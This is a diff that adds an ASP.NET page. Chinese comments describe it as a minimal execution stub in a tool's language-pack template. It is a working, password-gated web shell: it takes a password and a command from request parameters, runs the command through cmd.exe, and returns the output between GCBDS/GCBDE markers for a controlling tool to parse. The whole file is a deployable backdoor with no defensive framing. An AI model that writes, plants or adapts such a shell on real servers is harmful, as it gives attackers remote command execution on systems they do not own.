@@ -1,0 +1,22 @@
+<%@ Page Language="C#" %>
+<%
+// 勾陈语言包模板 aspx——最小执行桩（现场按需改写；占位符契约只认 {pass}）
+// 协议：k=口令、c=命令文本；输出包裹 GCBDS…GCBDE 供 entry_exec marker 切取。
+string gk = Request["k"];
+string gc = Request["c"];
+if (gk != "{pass}" || string.IsNullOrEmpty(gc)) { Response.StatusCode = 404; Response.End(); }
+Response.ContentType = "text/plain";
+Response.Write("GCBDS");
+var psi = new System.Diagnostics.ProcessStartInfo(Environment.GetEnvironmentVariable("COMSPEC") ?? "cmd.exe", "/c " + gc + " 2>&1");
+psi.RedirectStandardOutput = true;
+psi.UseShellExecute = false;
+using (var p = System.Diagnostics.Process.Start(psi))
+{
+    string so = p.StandardOutput.ReadToEnd();
+    if (so.Length > 65536) so = so.Substring(0, 65536);
+    Response.Write(so);
+    p.WaitForExit();
+}
+Response.Write("GCBDE");
+Response.End();
+%>
